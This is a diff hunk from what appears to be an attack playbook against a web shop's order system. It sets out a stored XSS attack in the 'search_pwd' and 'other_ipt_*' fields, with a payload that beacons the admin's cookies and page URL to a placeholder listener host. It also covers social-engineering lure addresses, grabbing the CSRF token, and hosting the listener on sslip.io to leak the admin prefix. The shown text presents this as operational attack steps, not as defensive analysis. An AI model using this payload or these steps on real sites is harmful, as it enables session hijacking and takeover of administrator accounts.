@@ -159,7 +159,7 @@ When brute is running and admin is known to be active (e.g. recent tinymce uploa
 2. **Inject XSS in `search_pwd` field**: this field has no format validation (unlike `email` which requires valid format). Payload example: `<img src=x onerror="new Image().src='https://LISTENER/hit?c='+document.cookie+'&u='+encodeURIComponent(location.href)">`
 3. **Also inject via `other_ipt_*` fields**: custom input fields defined per-product; no sanitization.
 4. **The `location.href` in the callback leaks the admin prefix** — the admin views orders at `/{prefix}/order/{id}`, so the URL in the beacon directly reveals the prefix.
-5. **Use social-engineering email addresses** to lure admin to click into the order detail: `<EMAIL-REDACTED>`, `<EMAIL-REDACTED>`.
+5. **Use social-engineering email addresses** to lure admin to click into the order detail: `user@example.com`, `user@example.com`.
 6. **CSRF token required**: GET `/` first to grab `<meta name="csrf-token">` + `XSRF-TOKEN` cookie, then POST with `_token` + `X-XSRF-TOKEN` header.
 7. **Listener must use correct domain/IP** that resolves from the admin's browser — use sslip.io pattern (`IP.sslip.io`) for self-signed HTTPS on a public IP.
 
